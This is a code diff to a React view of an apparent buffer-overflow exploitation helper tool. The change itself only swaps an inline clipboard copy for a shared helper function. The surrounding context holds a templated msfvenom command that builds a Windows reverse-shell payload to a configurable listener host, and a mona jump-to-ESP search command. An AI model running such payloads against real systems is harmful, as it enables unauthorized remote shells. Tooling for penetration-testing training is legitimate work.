@@ -9,7 +9,7 @@ import {
   patternCreate, patternOffset, parseBadChars, goodBytes,
   toPython, toCArray, badCharString, fuzzerScript, exploitScript,
 } from "./overflow"
-import { ToastFn } from "../shell/Toast"
+import { ToastFn, copyWithToast } from "../shell/Toast"
 
 export default function OverflowView({ onToast }: { onToast: ToastFn }) {
   const { t } = useTranslation()
@@ -41,10 +41,7 @@ export default function OverflowView({ onToast }: { onToast: ToastFn }) {
   const msfCmd = `msfvenom -p windows/shell_reverse_tcp LHOST=${lhost || "LHOST"} LPORT=${lport || "LPORT"} EXITFUNC=thread -b "${badStr}" -f python -v shellcode`
   const monaJmp = `!mona jmp -r esp -cpb "${badStr}"`
 
-  const copy = (text: string) => {
-    void navigator.clipboard.writeText(text)
-    onToast(t("overflow.copied"))
-  }
+  const copy = (text: string) => copyWithToast(text, onToast, t("overflow.copied"))
   const saveFile = async (name: string, content: string) => {
     const dir = await open({ directory: true })
     if (typeof dir !== "string") return
